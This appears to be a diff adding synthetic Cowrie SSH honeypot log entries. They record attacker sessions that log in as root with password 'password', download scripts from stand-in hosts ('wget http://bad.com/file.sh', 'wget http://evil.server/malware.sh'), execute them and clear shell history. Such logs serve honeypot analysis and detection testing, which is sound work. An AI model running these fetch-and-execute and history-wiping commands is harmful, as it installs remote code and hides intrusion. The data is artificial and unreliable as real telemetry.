+{"eventid": "cowrie.command.input", "session": "s31", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "wget http://bad.com/file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "whoami"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "id"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "./file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "history -c"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "pwd"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "chmod +x file.sh"}
+{"eventid": "cowrie.command.input", "session": "s31", "input": "ls -la"}
+{"eventid": "cowrie.session.closed", "session": "s31", "duration": 3353.4739372138356}
+{"eventid": "cowrie.session.connect", "session": "s32", "src_ip": "225.124.244.158"}
+{"eventid": "cowrie.login.success", "session": "s32", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s32", "input": "wget http://evil.server/malware.sh -O /tmp/script.sh"}
+{"eventid": "cowrie.session.closed", "session": "s32", "duration": 11.488417450893738}
+{"eventid": "cowrie.session.connect", "session": "s33", "src_ip": "99.46.250.61"}
+{"eventid": "cowrie.login.success", "session": "s33", "username": "root", "password": "password"}
+{"eventid": "cowrie.command.input", "session": "s33", "input": "wget http://evil.server/malware.sh -O /tmp/script.sh"}
+{"eventid": "cowrie.session.closed", "session": "s33", "duration": 10.53685984134799}
